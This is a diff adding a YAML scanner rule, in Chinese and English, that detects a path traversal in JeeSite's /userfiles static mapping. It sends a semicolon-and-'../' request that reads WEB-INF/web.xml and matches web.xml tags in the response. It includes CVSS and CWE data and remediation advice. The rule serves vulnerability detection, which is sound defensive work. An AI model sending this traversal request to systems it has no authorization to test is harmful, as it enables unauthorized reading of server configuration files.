@@ -1,0 +1,55 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-jeesite-userfiles-webxml-read
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/userfiles;/userfiles/../WEB-INF/web.xml"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "分号截断静态映射后穿越读 WEB-INF/web.xml"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      <listener-class>
+      <display-name>
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 84
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: ''
+Lang: [java]
+Tags: [traversal, fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "JeeSite userfiles 路径穿越读取 WEB-INF/web.xml"
+    Description: |
+      JeeSite 快速开发平台的 /userfiles 静态映射可借分号与 ../ 穿越读取 WEB-INF/web.xml 等部署文件。
+      判定依据：响应回显 web.xml 固有的 <listener-class>/<display-name> 标签；静态目录正常只返回用户上传文件，出现部署描述符内容即证明穿越成功，误报率低。
+    Solution: |
+      升级 JeeSite；静态资源服务限定根目录并过滤 .. 与分号。
+  en:
+    Name: "JeeSite userfiles Path Traversal web.xml Read"
+    Description: |
+      The /userfiles static mapping of JeeSite allows reading WEB-INF/web.xml via semicolon and ../ traversal.
+      Detection: the response echoes intrinsic web.xml tags <listener-class>/<display-name>; the static directory normally serves uploads only, so descriptor content proves traversal.
+    Solution: |
+      Upgrade JeeSite; pin the static root and filter .. and semicolons.
